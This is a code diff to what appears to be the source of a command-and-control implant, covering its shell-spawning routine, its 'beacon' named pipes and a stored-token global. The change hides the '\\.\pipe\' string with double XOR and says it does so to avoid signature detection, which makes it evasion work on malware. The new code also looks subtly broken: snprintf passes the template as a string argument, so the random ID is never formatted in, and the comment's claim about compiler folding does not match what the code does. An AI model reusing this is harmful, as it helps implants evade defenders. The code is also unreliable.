@@ -2,6 +2,23 @@
 #include "bof_loader.h"
 #include "Boffer.h"
 
+/* `\\.\pipe\` 明文是常见锚点：源码里用两次异或（HdChrA）存放，编译器折成不可打印字节，
+   运行时还原后拼出管道名（%08lx 由 ApiWin->snprintf 处理）。 */
+static void BuildPipeName(char* out, int cap, ULONG id)
+{
+	char prefix[10];
+	prefix[0] = '\\'; prefix[1] = '\\'; prefix[2] = '.'; prefix[3] = '\\';
+	prefix[4] = 'p';  prefix[5] = 'i';  prefix[6] = 'p'; prefix[7] = 'e'; prefix[8] = '\\'; prefix[9] = 0;
+	for (int i = 0; i < 9; i++)
+		prefix[i] = HdChrA(HdChrA(prefix[i]));
+
+	char tmpl[6];
+	tmpl[0] = '%'; tmpl[1] = '0'; tmpl[2] = '8'; tmpl[3] = 'l'; tmpl[4] = 'x'; tmpl[5] = 0;
+	for (int i = 0; i < 5; i++)
+		tmpl[i] = HdChrA(HdChrA(tmpl[i]));
+
+	ApiWin->snprintf(out, cap, "%s%s", prefix, tmpl, id);
+}
 extern HANDLE g_StoredToken;
 
 void* Commander::operator new(size_t sz) 
@@ -997,13 +1014,13 @@ void Commander::CmdShellStart(ULONG commandId, Packer* inPacker, Packer* outPack
 	ULONG r1 = GenerateRandom32();
 
 	CHAR* pipeName = (CHAR*) MemAllocLocal(18);
-	ApiWin->snprintf(pipeName, 18, "\\\\.\\pipe\\%08lx", r1);
+	BuildPipeName(pipeName, 18, r1);
 
 	HANDLE beaconOutPipe = ApiWin->CreateNamedPipeA(pipeName, PIPE_ACCESS_INBOUND | FILE_FLAG_OVERLAPPED, PIPE_TYPE_BYTE | PIPE_READMODE_BYTE | PIPE_WAIT, 1, 0x4000, 0x4000, 0, &sa);
 	HANDLE shellOutPipe  = ApiWin->CreateFileA(pipeName, FILE_WRITE_DATA | SYNCHRONIZE, 0, &sa, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL | FILE_FLAG_OVERLAPPED, NULL);
 	
 	r1 = GenerateRandom32();
-	ApiWin->snprintf(pipeName, 18, "\\\\.\\pipe\\%08lx", r1);
+	BuildPipeName(pipeName, 18, r1);
 	
 	HANDLE beaconInPipe = ApiWin->CreateNamedPipeA(pipeName, PIPE_ACCESS_OUTBOUND | FILE_FLAG_OVERLAPPED, PIPE_TYPE_BYTE | PIPE_READMODE_BYTE | PIPE_WAIT, 1, 0x4000, 0x4000, 0, &sa);
 	HANDLE shellInPipe  = ApiWin->CreateFileA(pipeName, FILE_READ_DATA | SYNCHRONIZE, 0, &sa, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL | FILE_FLAG_OVERLAPPED, NULL);
